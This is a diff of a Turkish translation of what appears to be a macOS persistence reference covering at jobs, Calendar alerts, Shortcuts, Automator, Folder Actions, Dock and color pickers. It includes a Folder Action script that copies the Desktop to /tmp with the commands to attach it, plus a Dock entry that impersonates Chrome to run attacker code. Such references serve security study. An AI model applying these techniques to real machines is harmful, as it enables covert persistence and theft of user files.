+Birlikte gelen `com.apple.atrun.plist` dosyasında `Disabled = true` ayarı bulunur; ancak launchd, etkin/devre dışı geçersiz kılma ayarlarını ayrı olarak saklar. macOS 26.5.2 test makinesinde `launchctl print-disabled system` komutu, birlikte gelen bu anahtara rağmen `com.apple.atrun` öğesini **etkin** olarak bildirdi. `at` işlerinin çalışacağını öne sürmeden önce etkin durumu kontrol edin:
 
 ```bash
 launchctl print-disabled system | grep 'com.apple.atrun'
 launchctl print system/com.apple.atrun
 ```
 
-Bir yönetici, devre dışı bırakılmış bir `atrun` hizmetini `launchctl` ile etkinleştirebilir; aşağıdaki tarihî örnek sistem hizmetinin durumunu değiştirir ve araştırma Mac'inde **çalıştırılmamıştır**:
+Bir yönetici, devre dışı bırakılmış bir `atrun` hizmetini `launchctl` ile etkinleştirebilir; aşağıdaki tarihî örnek sistem hizmetinin durumunu değiştirir ve araştırma Mac'inde **çalıştırılmamıştır** :
 
 ```bash
 sudo launchctl load -F /System/Library/LaunchDaemons/com.apple.atrun.plist
 ```
 
-Bu, 1 saat içinde bir dosya oluşturacak:
+Bu, 1 saat içinde bir dosya oluşturur:
 
 ```bash
 echo "echo 11 > /tmp/at.txt" | at now+1
 ```
 
-İş kuyruğunu `atq` kullanarak kontrol edin:
+İş kuyruğunu `atq:` komutunu kullanarak kontrol edin:
 
 ```shell-session
 sh-3.2# atq
@@ -1027,7 +1027,7 @@ sh-3.2# atq
 22	Wed Apr 28 00:29:00 2021
 ```
 
-Yukarıda zamanlanmış iki iş görebiliriz. `at -c JOBNUMBER` kullanarak işin ayrıntılarını yazdırabiliriz.
+Yukarıda zamanlanmış iki iş görebiliriz. `at -c JOBNUMBER` komutunu kullanarak işin ayrıntılarını yazdırabiliriz.
 
 ```shell-session
 sh-3.2# at -c 26
@@ -1061,9 +1061,9 @@ echo 11 > /tmp/at.txt
 ```
 
 > [!WARNING]
-> AT görevleri etkin değilse oluşturulan görevler yürütülmez.
+> AT görevleri etkin değilse oluşturulan görevler çalıştırılmaz.
 
-**job files** `/private/var/at/jobs/` konumunda bulunabilir.
+**İş dosyaları** `/private/var/at/jobs/` konumunda bulunabilir.
 
 ```
 sh-3.2# ls -l /private/var/at/jobs/
@@ -1074,48 +1074,48 @@ total 32
 -rwx------  1 root  wheel  803 Apr 27 00:46 a0001a019bdcd2
 ```
 
-Dosya adı kuyruğu, iş numarasını ve çalışmasının zamanlandığı saati içerir. Örneğin `a0001a019bdcd2` dosyasına bakalım.
+Dosya adı kuyruğu, iş numarasını ve çalıştırılmasının zamanlandığı saati içerir. Örneğin `a0001a019bdcd2` dosyasına bir göz atalım.
 
-- `a` - kuyruktur
-- `0001a` - onaltılık sistemde iş numarasıdır, `0x1a = 26`
-- `019bdcd2` - onaltılık sistemde zamandır. Epoch'tan bu yana geçen dakikaları temsil eder. `0x019bdcd2`, ondalık sistemde `26991826` değerine karşılık gelir. Bunu 60 ile çarparsak `1619509560` elde ederiz; bu da `GMT: 2021. April 27., Tuesday 7:46:00` zamanıdır.
+- `a` - bu kuyruktur
+- `0001a` - onaltılık biçimde iş numarası, `0x1a = 26`
+- `019bdcd2` - onaltılık biçimde zaman. Epoch'tan bu yana geçen dakikaları ifade eder. `0x019bdcd2`, ondalık biçimde `26991826` değeridir. Bunu 60 ile çarparsak `1619509560` elde ederiz; bu da `GMT: 2021. April 27., Tuesday 7:46:00` tarih ve saatine karşılık gelir.
 
-İş dosyasını yazdırırsak, `at -c` kullanarak elde ettiğimiz bilgilerin aynısını içerdiğini görürüz.
+İş dosyasını yazdırırsak, `at -c` komutunu kullanarak elde ettiğimiz bilgilerin aynısını içerdiğini görürüz.
 
-### Calendar açık dosya uyarıları
+### <span class="translation-source-anchor" id="calendar-open-file-alerts"></span>Takvim dosyası açma uyarıları
 
-- **Yazma hedefi:** Bir Calendar etkinliğinin özel **Open file** uyarısında **önceden seçilmiş** yürütülebilir bir uygulama paketi veya başka bir dosya. Uyarının kendisini oluşturmak veya düzenlemek için Calendar üzerinden ya da kabul edilen bir takvim veri kaynağı aracılığıyla ilgili takvim etkinliğine erişim gerekir; rastgele bir dosyaya yazmak uyarı oluşturmaz.
-- **Tetikleyici:** Calendar'ın etkinliği işlediği Mac'te uyarının zamanlanan saati. Yinelenen bir etkinlik bu eylemi tekrarlayabilir. [Apple'ın güncel Calendar kılavuzu](https://support.apple.com/guide/calendar/icl1012/mac), macOS 26'da **Custom → Open file** uyarı seçeneğinin bulunduğunu doğrular.
-- **Yürütme kimliği ve koşullar:** Calendar, seçilen dosyayı ilişkili uygulaması aracılığıyla oturum açmış kullanıcı için açar. Bir uygulama paketinin başlatılması, Gatekeeper, quarantine ve diğer macOS denetimlerine bağlı olarak kodunu bu kullanıcı olarak çalıştırabilir. Düz bir betik dosyası yalnızca bir düzenleyicide açılabilir; uzantısı tek başına kodun çalıştırılacağını kanıtlamaz.
+- **Yazma hedefi:** Çalıştırılabilir bir uygulama paketi veya bir Takvim etkinliğinin özel **Dosyayı aç** uyarısı tarafından **zaten seçilmiş** başka bir dosya. Uyarının kendisini oluşturmak veya düzenlemek, Takvim ya da kabul edilmiş bir takvim veri kaynağı üzerinden ilgili etkinliğe erişim gerektirir; rastgele bir dosyaya yazmak uyarı oluşturmaz.
+- **Tetikleyici:** Takvim'in etkinliği işlediği Mac'te uyarının planlanan saati. Yinelenen bir etkinlik bu işlemi tekrarlayabilir. [Apple'ın güncel Takvim kılavuzu](https://support.apple.com/guide/calendar/icl1012/mac), macOS 26'da **Özel → Dosyayı aç** uyarı seçeneğini doğruluyor.
+- **Çalıştırma kimliği ve kısıtlamalar:** Takvim, seçilen dosyayı oturum açmış kullanıcı için ilişkili uygulaması aracılığıyla açar. Bir uygulama paketinin başlatılması, Gatekeeper, karantina ve diğer macOS denetimlerine tabi olarak kodunu bu kullanıcı olarak çalıştırabilir. Düz bir betik dosyası yalnızca bir düzenleyicide açılabilir; dosya uzantısı tek başına kodun çalıştırıldığını kanıtlamaz.
 
-Adayı güvenli bir şekilde değerlendirmek için Calendar'daki etkinliğin uyarısını ve seçilen dosyanın izinlerini inceleyin. Bu yol Apple'ın kılavuzunda belgelenmiştir ve canlı bir takvimi değiştirmeyi ve masaüstü etkinliğini beklemeyi gerektireceğinden araştırma Mac'inde denenmemiştir. Geçici bir hesapta yalnızca işaretleyici oluşturan bir uygulama paketi seçilebilir, yakın bir zamana Open file uyarısı ayarlanabilir, başlatma doğrulanabilir ve ardından etkinlik ile uygulama silinebilir.
+Bir adayı güvenli biçimde değerlendirmek için Takvim'deki etkinlik uyarısını ve seçilen dosyanın izinlerini inceleyin. Bu yol, Apple'ın kılavuzundan belgelenmiştir ve canlı bir takvimi değiştireceği ve bir masaüstü etkinliğini beklemeyi gerektireceği için araştırma Mac'inde **çalıştırılmamıştır** . Geçici bir hesapta, yalnızca işaretleyici içeren bir uygulama paketi seçip yakın bir zamana Dosyayı aç uyarısı ayarlayarak başlatıldığını doğrulayabilir, ardından etkinliği ve uygulamayı silebilirsiniz.
 
-### macOS'te Shortcuts otomasyonları
+### <span class="translation-source-anchor" id="shortcuts-automations-on-macos"></span>macOS'te Kestirmeler otomasyonları
 
-- **Yazma hedefi:** Bir kısayolun eylemi tarafından **önceden referans verilmiş** yürütülebilir bir dosya veya yetkili bir kullanıcının düzenleyebildiği mevcut bir kısayol. Rastgele bir `.shortcut` dosyası ya da belgelenmemiş bir Shortcuts veritabanına yazmak, desteklenen bir otomasyon kayıt yöntemi değildir.
-- **Tetikleyici ve kimlik:** Günün saati veya bir uygulama etkinliği gibi önceden yapılandırılmış, etkinleştirilmiş bir otomasyon etkinliği, kısayolu oturum açmış kullanıcı için çalıştırır. [Apple'ın güncel Mac otomasyon kılavuzu](https://support.apple.com/guide/shortcuts-mac/add-automations-apdfbdbd7123/mac), desteklenen etkinlikleri listeler, otomasyonun hangi durumlarda sormadan çalışabileceğini açıklar ve bir tetikleyicinin nasıl kaldırılacağını anlatır. [Apple'ın Shortcuts gizlilik kılavuzu](https://support.apple.com/guide/shortcuts-mac/apdfeb05586f/mac), betik eylemleri için **Allow Running Scripts** seçeneğinin gerekli olduğunu belirtir; ayrıca tek tek eylemler yine de izin isteyebilir.
+- **Yazma hedefi:** Bir kestirmenin eylemi tarafından **zaten başvurulan** bir yürütülebilir dosya veya yetkili bir kullanıcının düzenleyebileceği mevcut bir kestirme. Rastgele bir `.shortcut` dosyası ya da belgelenmemiş bir Kestirmeler veritabanına yazmak, desteklenen bir otomasyon kaydı yöntemi değildir.
+- **Tetikleyici ve kimlik:** Daha önce yapılandırılmış ve etkinleştirilmiş bir otomasyon olayı (örneğin günün saati veya bir uygulama olayı), oturum açmış kullanıcı için kestirmeyi çalıştırır. [Apple'ın Mac için güncel otomasyon kılavuzu](https://support.apple.com/guide/shortcuts-mac/add-automations-apdfbdbd7123/mac), desteklenen olayları listeler, bir otomasyonun ne zaman sormadan çalışabileceğini açıklar ve tetikleyicinin nasıl kaldırılacağını belirtir. [Apple'ın Kestirmeler gizlilik kılavuzu](https://support.apple.com/guide/shortcuts-mac/apdfeb05586f/mac), betik eylemleri için **Betiklerin Çalıştırılmasına İzin Ver** seçeneğini zorunlu kılar; tek tek eylemler yine de izin isteyebilir.
 
-Bu, yalnızca mevcut eylem yazılabilir bir hedefi yüklediğinde geçerli olan koşullu bir yazmadan yürütmeye yoludur. Arayüz üzerinden yeni bir otomasyon oluşturmak canlı ayarları değiştireceğinden araştırma Mac'inde denenmemiştir. Geçici bir hesapta sahibi, betiği `/tmp/ht-shortcuts-marker` dosyasına dokunan bir günün saati kısayolu yapılandırabilir, gerekli izinleri etkinleştirebilir, etkinlikten sonra işaretleyiciyi doğrulayabilir ve ardından otomasyonu, kısayolu ve işaretleyiciyi silebilir.
+Bu, **yalnızca mevcut eylem yazılabilir bir hedefi yüklediğinde** geçerli olan koşullu bir yazmadan çalıştırmaya yoludur. Arayüz üzerinden yeni bir otomasyon oluşturmak canlı ayarları değiştirir ve araştırma Mac'inde denenmemiştir. Geçici bir hesapta, hesap sahibi betiği `/tmp/ht-shortcuts-marker` dosyasına dokunan bir günün saati kestirmesi yapılandırabilir, gerekli izinleri etkinleştirebilir, olaydan sonra işaretleyiciyi doğrulayabilir ve ardından otomasyonu, kestirmeyi ve işaretleyiciyi silebilir.
 
-### Automator eylemleri ve Quick Actions
+### <span class="translation-source-anchor" id="automator-actions-and-quick-actions"></span>Automator eylemleri ve Hızlı Eylemler
 
-- **Yazma hedefleri:** Eylem paketleri için `~/Library/Automator/*.action` (kullanıcı) ve `/Library/Automator/*.action` (yönetici). Kaydedilmiş bir Quick Action iş akışı genellikle `~/Library/Services/*.workflow` konumunda tutulur; kullanıcının seçtiği gerçek iş akışı yolunu kontrol edin. [Apple'ın Automator framework referansı](https://developer.apple.com/documentation/automator), eylem arama dizinlerini listeler.
-- **Tetikleyici:** Automator çalıştığında kullanılabilir eylem paketlerini yükler, ancak bir eylemin görevi yalnızca onu kullanan bir iş akışı çalıştırıldığında yürütülür. Bir Quick Action, kullanıcı onu Finder, Services veya başka bir görünür menüden seçtiğinde çalışır. Bir Folder Action iş akışı, öğeler **önceden ilişkilendirilmiş** klasörüne eklendiğinde; bir Calendar Alarm iş akışı ise etkinliğin zamanında çalışır. [Apple'ın iş akışı türleri](https://support.apple.com/guide/automator/aut7cac58839/mac) bu etkinlikleri birbirinden ayırır. Yalnızca bir eylem veya iş akışı yazmak, bir klasörü ilişkilendirmez veya takvim etkinliği zamanlamaz.
-- **Yürütme kimliği ve koşullar:** İş akışını çalıştıran hesap; Automator veya çağıran uygulama eylemi yüklemeli ve geçerli kod imzalama ya da gizlilik denetimleri buna izin vermelidir. Etkin bir iş akışının zaten referans verdiği yazılabilir bir eylem paketi, yeni bir eylem yükleyip seçilmesini beklemekten farklı bir durumdur.
+- **Yazma hedefleri:** Eylem paketleri için `~/Library/Automator/*.action` (kullanıcı) ve `/Library/Automator/*.action` (yönetici). Kaydedilmiş bir Hızlı Eylem iş akışı genellikle `~/Library/Services/*.workflow` konumunda tutulur; kullanıcının seçtiği gerçek iş akışı yolunu kontrol edin. [Apple'ın Automator çerçevesi başvurusu](https://developer.apple.com/documentation/automator), eylem arama dizinlerini listeler.
+- **Tetikleyici:** Automator çalıştırıldığında kullanılabilir eylem paketlerini yükler, ancak bir eylemin görevi, onu kullanan bir iş akışı yürütüldüğünde çalışır. Hızlı Eylem, kullanıcı onu Finder, Servisler veya görünür başka bir menüden seçtiğinde çalışır. Klasör Eylemi iş akışı, öğeler **önceden iliştirilmiş** klasörüne eklendiğinde çalışır; Takvim Alarmı iş akışı ise etkinlik saatinde çalışır. [Apple'ın iş akışı türleri](https://support.apple.com/guide/automator/aut7cac58839/mac) bu olayları birbirinden ayırır. Yalnızca bir eylem veya iş akışı yazmak, bir klasörü iliştirmez ya da takvim etkinliği planlamaz.
+- **Yürütme kimliği ve koşullar:** İş akışını çalıştıran hesap; Automator veya çağıran uygulama eylemi yüklemeli ve geçerli kod imzalama ya da gizlilik denetimleri çalışmasına izin vermelidir. Etkin bir iş akışının zaten başvurduğu yazılabilir bir eylem paketi, yeni bir eylem yükleyip seçilmesini beklemekten farklı bir durumdur.
 
-macOS 26.5.2 test Mac'inde kullanıcıya ait `Automator` ve `Services` dizinleri mevcuttu; `/Library/Automator` yoktu. Hiçbir canlı iş akışı oluşturulmadı, ilişkilendirilmedi veya çalıştırılmadı. Belirli bir yükleme yolunu doğrulamak için geçici bir hesapta yalnızca işaretleyici oluşturan bir eylem/iş akışı kullanın. Ayrı [Folder Actions](#folder-actions) bölümü bu etkinlik kaynağını daha ayrıntılı ele alır.
+Kullanıcıya ait `Automator` ve `Services` dizinleri macOS 26.5.2 test Mac'inde mevcuttu; `/Library/Automator` mevcut değildi. Çalışan bir iş akışı oluşturulmadı, iliştirilmedi veya yürütülmedi. Belirli bir yükleme yolunu doğrulamak için tek kullanımlık bir hesap ve yalnızca işaretleyici içeren bir eylem/iş akışı kullanın. Ayrı [Klasör Eylemleri](#folder-actions) bölümü bu olay kaynağını daha ayrıntılı ele alır.
 
-### Folder Actions
+### <span class="translation-source-anchor" id="folder-actions"></span>Klasör Eylemleri
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0024/](https://theevilbit.github.io/beyond/beyond_0024/)<sup>[[17]](#references)</sup>\
-Writeup: [https://posts.specterops.io/folder-actions-for-persistence-on-macos-8923f222343d](https://posts.specterops.io/folder-actions-for-persistence-on-macos-8923f222343d)<sup>[[18]](#references)</sup>
+Açıklama: [https://theevilbit.github.io/beyond/beyond_0024/](https://theevilbit.github.io/beyond/beyond_0024/)<sup>[[17]](#references)</sup>\
+Açıklama: [https://posts.specterops.io/folder-actions-for-persistence-on-macos-8923f222343d](https://posts.specterops.io/folder-actions-for-persistence-on-macos-8923f222343d)<sup>[[18]](#references)</sup>
 
-- Sandbox'ı aşmak için kullanışlıdır: [✅](https://emojipedia.org/check-mark-button)
-  - Ancak Folder Actions'ı yapılandırmak için **`System Events`** ile iletişim kuracak argümanlarla `osascript` çağırabilmeniz gerekir.
-- TCC bypass: [🟠](https://emojipedia.org/large-orange-circle)
-  - Desktop, Documents ve Downloads gibi bazı temel TCC izinlerine sahiptir.
+- Sandbox'ı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Ancak Klasör Eylemlerini yapılandırabilmek için **`System Events`** ile iletişim kurmak üzere `osascript`'i bağımsız değişkenlerle çağırabilmeniz gerekir.
+- TCC'yi aşma: [🟠](https://emojipedia.org/large-orange-circle)
+  - Masaüstü, Belgeler ve İndirilenler gibi bazı temel TCC izinlerine sahiptir.
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-14"></span>Konum
 
 - **`/Library/Scripts/Folder Action Scripts`**
   - Root gerekir
@@ -1123,18 +1123,18 @@ Writeup: [https://posts.specterops.io/folder-actions-for-persistence-on-macos-89
 - **`~/Library/Scripts/Folder Action Scripts`**
   - **Tetikleyici**: Belirtilen klasöre erişim
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-10"></span>Açıklama ve İstismar
 
-Folder Actions; öğe ekleme, kaldırma veya klasör penceresini açma ya da yeniden boyutlandırma gibi eylemler dahil, bir klasördeki değişikliklerle otomatik olarak tetiklenen betiklerdir. Bu eylemler çeşitli görevler için kullanılabilir ve Finder arayüzü veya terminal komutları gibi farklı yollarla tetiklenebilir.<sup>[[17]](#references)[[18]](#references)</sup>
+Klasör Eylemleri; öğe ekleme, kaldırma veya klasör penceresini açma ya da yeniden boyutlandırma gibi değişikliklerle otomatik olarak tetiklenen betiklerdir. Bu eylemler çeşitli görevler için kullanılabilir ve Finder arayüzü ya da Terminal komutları gibi farklı yollarla tetiklenebilir.<sup>[[17]](#references)[[18]](#references)</sup>
 
-Folder Actions'ı ayarlamak için şu seçenekler vardır:
+Klasör Eylemlerini ayarlamak için şu seçenekleriniz vardır:
 
-1. [Automator](https://support.apple.com/guide/automator/welcome/mac) ile bir Folder Action iş akışı oluşturup bunu hizmet olarak yüklemek.
-2. Bir klasörün bağlam menüsündeki Folder Actions Setup aracılığıyla betiği elle ilişkilendirmek.
-3. Bir Folder Action'ı programlı olarak ayarlamak için `System Events.app` uygulamasına Apple Event mesajları gönderen OSAScript kullanmak.
-   - Bu yöntem, eylemi sisteme yerleştirerek bir kalıcılık düzeyi sağladığından özellikle kullanışlıdır.
+1. [Automator](https://support.apple.com/guide/automator/welcome/mac) ile bir Klasör Eylemi iş akışı oluşturup bunu servis olarak yükleme.
+2. Bir klasörün bağlam menüsündeki Klasör Eylemleri Ayarı aracılığıyla bir betiği elle iliştirme.
+3. Program aracılığıyla bir Klasör Eylemi ayarlamak üzere `System Events.app`'e Apple Event mesajları göndermek için OSAScript kullanma.
+   - Bu yöntem, eylemi sisteme yerleştirerek kalıcılık sağlaması bakımından özellikle kullanışlıdır.
 
-Aşağıdaki betik, bir Folder Action tarafından çalıştırılabilecek bir örnektir:
+Aşağıdaki betik, bir Klasör Eylemi tarafından çalıştırılabilecek bir örnektir:
 
 ```applescript
 // source.js
@@ -1146,13 +1146,13 @@ app.doShellScript("mkdir /tmp/asd123");
 app.doShellScript("cp -R ~/Desktop /tmp/asd123");
 ```
 
-Yukarıdaki betiği Folder Actions tarafından kullanılabilir hâle getirmek için şu komutla derleyin:
+Yukarıdaki betiği Klasör Eylemleriyle kullanılabilir hâle getirmek için şu komutla derleyin:
 
 ```bash
 osacompile -l JavaScript -o folder.scpt source.js
 ```
 
-Script derlendikten sonra, aşağıdaki scripti çalıştırarak Folder Actions'ı yapılandırın. Bu script, Folder Actions'ı genel olarak etkinleştirir ve daha önce derlenen scripti Desktop klasörüne bağlar.
+Betiği derledikten sonra aşağıdaki betiği çalıştırarak Klasör Eylemlerini ayarlayın. Bu betik, Klasör Eylemlerini genel olarak etkinleştirir ve önceden derlenmiş betiği özellikle Masaüstü klasörüne iliştirir.
 
 ```javascript
 // Enabling and attaching Folder Action
@@ -1164,15 +1164,15 @@ se.folderActions.push(fa)
 fa.scripts.push(myScript)
 ```
 
-Kurulum betiğini şu şekilde çalıştırın:
+Kurulum betiğini şu komutla çalıştırın:
 
 ```bash
 osascript -l JavaScript /Users/username/attach.scpt
 ```
 
-- Bu kalıcılığı GUI aracılığıyla uygulamanın yolu:
+- Bu kalıcılığı GUI üzerinden uygulamanın yolu:
 
-Çalıştırılacak betik budur:
+Çalıştırılacak betik:
 
 ```applescript:source.js
 var app = Application.currentApplication();
@@ -1192,48 +1192,48 @@ mkdir -p "$HOME/Library/Scripts/Folder Action Scripts"
 mv /tmp/folder.scpt "$HOME/Library/Scripts/Folder Action Scripts"
 ```
 
-Ardından `Folder Actions Setup` uygulamasını açın, **izlemek istediğiniz klasörü** seçin ve sizin durumunuzda **`folder.scpt`** dosyasını seçin (benim durumumda dosyaya output2.scp adını verdim):
+Ardından `Folder Actions Setup` uygulamasını açın, **izlemek istediğiniz klasörü seçin** ve sizin durumunuzda **`folder.scpt`** dosyasını seçin (benim durumumda dosyaya output2.scp adını verdim):
 
 <figure><img src="../images/image (39).png" alt="" width="297"><figcaption></figcaption></figure>
 
-Şimdi **Finder** ile bu klasörü açarsanız betiğiniz çalıştırılır.
+Şimdi bu klasörü **Finder** ile açarsanız betiğiniz çalıştırılır.
 
-Bu yapılandırma, base64 biçiminde **`~/Library/Preferences/com.apple.FolderActionsDispatcher.plist`** konumundaki **plist** dosyasında saklanıyordu.
+Bu yapılandırma, base64 biçiminde **`~/Library/Preferences/com.apple.FolderActionsDispatcher.plist`** konumunda bulunan **plist** dosyasına kaydedildi.
 
-Şimdi bu persistence ayarını GUI erişimi olmadan hazırlamayı deneyelim:
+Şimdi bu kalıcılığı GUI erişimi olmadan hazırlamayı deneyelim:
 
-1. Yedeklemek için **`~/Library/Preferences/com.apple.FolderActionsDispatcher.plist`** dosyasını `/tmp` konumuna **kopyalayın**:
+1. Yedeklemek için **`~/Library/Preferences/com.apple.FolderActionsDispatcher.plist`** öğesini `/tmp` konumuna kopyalayın:
    - `cp ~/Library/Preferences/com.apple.FolderActionsDispatcher.plist /tmp`
-2. Az önce ayarladığınız Folder Actions öğelerini **kaldırın**:
+2. Az önce ayarladığınız Klasör Eylemlerini **kaldırın** :
 
 <figure><img src="../images/image (40).png" alt=""><figcaption></figcaption></figure>
 
-Artık ortamımız boş olduğuna göre:
+Artık boş bir ortamımız olduğuna göre
 
 3. Yedek dosyayı kopyalayın: `cp /tmp/com.apple.FolderActionsDispatcher.plist ~/Library/Preferences/`
-4. Bu yapılandırmayı kullanması için Folder Actions Setup.app uygulamasını açın: `open "/System/Library/CoreServices/Applications/Folder Actions Setup.app/"`
+4. Bu yapılandırmayı yüklemek için Folder Actions Setup.app'i açın: `open "/System/Library/CoreServices/Applications/Folder Actions Setup.app/"`
 
 > [!CAUTION]
-> Bu bende işe yaramadı, ancak writeup'taki talimatlar bunlar:(
+> Bu bende işe yaramadı ama yazıdaki talimatlar şöyleydi:(
 
-### Dock kısayolları
+### <span class="translation-source-anchor" id="dock-shortcuts"></span>Dock kısayolları
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0027/](https://theevilbit.github.io/beyond/beyond_0027/)<sup>[[19]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0027/](https://theevilbit.github.io/beyond/beyond_0027/)<sup>[[19]](#references)</sup>
 
-- sandbox'ı bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Ancak sistemin içine kötü amaçlı bir uygulama yüklemiş olmanız gerekir
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Sandbox'ı atlatmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Ancak sisteme kötü amaçlı bir uygulama yüklemiş olmanız gerekir
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-15"></span>Konum
 
 - `~/Library/Preferences/com.apple.dock.plist`
-  - **Tetikleyici**: Kullanıcı Dock içindeki uygulamaya tıkladığında
+  - **Tetikleyici**: Kullanıcı Dock'taki uygulamaya tıkladığında
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-11"></span>Açıklama ve Sömürü
 
-Dock'ta görünen tüm uygulamalar plist içinde belirtilir: **`~/Library/Preferences/com.apple.dock.plist`**<sup>[[19]](#references)</sup>
+Dock'ta görünen tüm uygulamalar şu plist dosyasında belirtilir: **`~/Library/Preferences/com.apple.dock.plist`**<sup>[[19]](#references)</sup>
 
-Şu komutla **bir uygulama eklemek** mümkündür:
+Yalnızca şunu kullanarak **bir uygulama eklemek** mümkündür:
 
 ```bash
 # Add /System/Applications/Books.app
@@ -1243,7 +1243,7 @@ defaults write com.apple.dock persistent-apps -array-add '<dict><key>tile-data</
 killall Dock
 ```
 
-Bir miktar **social engineering** kullanarak dock içinde örneğin **Google Chrome'u taklit edebilir** ve kendi script'inizi gerçekten çalıştırabilirsiniz:
+Biraz **sosyal mühendislik** kullanarak Dock'ta örneğin Google Chrome gibi **başka bir uygulamanın kimliğine bürünebilir** ve aslında kendi betiğinizi çalıştırabilirsiniz:
 
 ```bash
 #!/bin/sh
@@ -1298,40 +1298,40 @@ defaults write com.apple.dock persistent-apps -array-add '<dict><key>tile-data</
 killall Dock
 ```
 
-### Giriş Yöntemleri
+### <span class="translation-source-anchor" id="input-methods"></span>Giriş Yöntemleri
 
-- **Yazma hedefi:** `~/Library/Input Methods/` (kullanıcı) veya `/Library/Input Methods/` (yönetici) konumuna yüklenmiş, kod içeren bir giriş yöntemi uygulama paketi. Bu, kendi başına keyfi kod yükü olmayan, Apple'ın düz metin `.inputplugin` klavye eşleme dosyalarından farklıdır.
-- **Tetikleyici:** Kullanıcı giriş kaynağını **Sistem Ayarları → Klavye → Metin Girişi** bölümünden ekler/etkinleştirir ve ardından seçer ya da kullanır. Bir paketin yalnızca dizine kopyalanmış olması, macOS'un onu başlatacağının kanıtı değildir. [Apple'ın güncel Giriş Kaynakları kılavuzu](https://support.apple.com/guide/mac-help/mchl84525d76/mac), kaynakların etkinleştirilmesini ve aralarında geçiş yapılmasını açıklar; [Apple'ın InputMethodKit belgeleri](https://developer.apple.com/documentation/inputmethodkit) ise kod içeren giriş yöntemlerini kapsar.
-- **Çalıştırma kimliği ve kontroller:** Yöntem, giriş yöntemi kaydı, kod imzalama ve güncel macOS güvenlik kontrollerine tabi olarak oturum açmış kullanıcı adına çalışır. Yazılabilir yürütülebilir dosyası olan mevcut etkin yöntemler için ayrıca yol ve imza incelemesi gerekir.
+- **Yazma hedefi:** Kullanıcı için `~/Library/Input Methods/` konumuna veya yönetici için `/Library/Input Methods/` konumuna yüklenmiş, kod içeren bir giriş yöntemi uygulama paketi. Bu, tek başına rastgele kod içeren bir yük olmayan, Apple'ın düz metin biçimindeki `.inputplugin` klavye eşleme dosyalarından farklıdır.
+- **Tetikleyici:** Kullanıcı giriş kaynağını **Sistem Ayarları → Klavye → Metin Girişi** bölümünde ekler/etkinleştirir ve ardından kaynağı seçer veya kullanır. Bir paketin yalnızca dizine kopyalanmış olması, macOS'un onu başlatacağını kanıtlamaz. [Apple'ın güncel Giriş Kaynakları kılavuzu](https://support.apple.com/guide/mac-help/mchl84525d76/mac), kaynakları etkinleştirme ve değiştirme işlemlerini açıklar; [Apple'ın InputMethodKit belgeleri](https://developer.apple.com/documentation/inputmethodkit), kod içeren giriş yöntemlerini ele alır.
+- **Çalıştırma kimliği ve kısıtlamalar:** Yöntem, giriş yöntemi kaydı, kod imzalama ve güncel macOS güvenlik denetimlerine tabi olarak oturum açmış kullanıcı adına çalışır. Yazılabilir bir yürütülebilir dosyaya sahip, hâlihazırda etkin giriş yöntemleri için ayrı bir yol ve imza incelemesi gerekir.
 
-Apple'ın [eski üçüncü taraf giriş yöntemi notu](https://developer.apple.com/library/archive/qa/qa1810/_index.html), belirli palet yöntemlerinin bu dizinlere kopyalanmasının, bunların Giriş Kaynakları'nda görünmesini bile sağlamayabileceği konusunda uyarıyordu. macOS 26.5.2 araştırma Mac'inde kullanıcı dizini mevcut, ancak herhangi bir paket yüklenmemiş veya etkinleştirilmemişti; bu nedenle bu, yerel çalışma zamanı sonucu değil, belgelenmiş koşullu bir yoldur.
+Apple'ın [üçüncü taraf giriş yöntemlerine ilişkin eski notu](https://developer.apple.com/library/archive/qa/qa1810/_index.html), belirli palet yöntemlerinin bu dizinlere kopyalanmasının, bunların Giriş Kaynakları'nda görünmesini bile sağlamadığı konusunda zaten uyarıyordu. macOS 26.5.2 araştırma Mac'inde kullanıcı dizini mevcut; ancak hiçbir paket yüklenmemiş veya etkinleştirilmemiş. Bu nedenle bu, yerel çalışma zamanı sonucu değil, koşullu olduğu belgelenmiş bir yoldur.
 
-### Renk Seçicileri
+### <span class="translation-source-anchor" id="color-pickers"></span>Renk Seçiciler
 
 Yazı: [https://theevilbit.github.io/beyond/beyond_0017](https://theevilbit.github.io/beyond/beyond_0017/)<sup>[[20]](#references)</sup>
 
 - Sandbox'ı atlatmak için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
   - Çok özel bir eylemin gerçekleşmesi gerekir
   - Başka bir sandbox'ın içinde kalırsınız
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-16"></span>Konum
 
 - `/Library/ColorPickers`
-  - Root gerekir
-  - Tetikleyici: Renk seçiciyi kullanma
+  - Root gerekli
+  - Tetikleyici: Renk seçiciyi kullan
 - `~/Library/ColorPickers`
-  - Tetikleyici: Renk seçiciyi kullanma
+  - Tetikleyici: Renk seçiciyi kullan
 
-#### Açıklama ve Exploit
+#### <span class="translation-source-anchor" id="description--exploit"></span>Açıklama ve istismar
 
-Kodunuzu içeren bir **renk seçici** paketi derleyin (örneğin [**bunu kullanabilirsiniz**](https://github.com/viktorstrate/color-picker-plus)), bir constructor ekleyin ([Ekran Koruyucu bölümündeki](macos-auto-start-locations.md#screen-saver) gibi) ve paketi `~/Library/ColorPickers` konumuna kopyalayın.<sup>[[20]](#references)</sup>
+**Bir renk seçici paketi derleyin** ve kodunuzu ekleyin (örneğin [**bunu kullanabilirsiniz**](https://github.com/viktorstrate/color-picker-plus)) ve bir oluşturucu ekleyin ([Ekran Koruyucu bölümündeki](macos-auto-start-locations.md#screen-saver) gibi) ve paketi `~/Library/ColorPickers` konumuna kopyalayın.<sup>[[20]](#references)</sup>
 
 Ardından, renk seçici tetiklendiğinde paketiniz de çalışmalıdır.
 
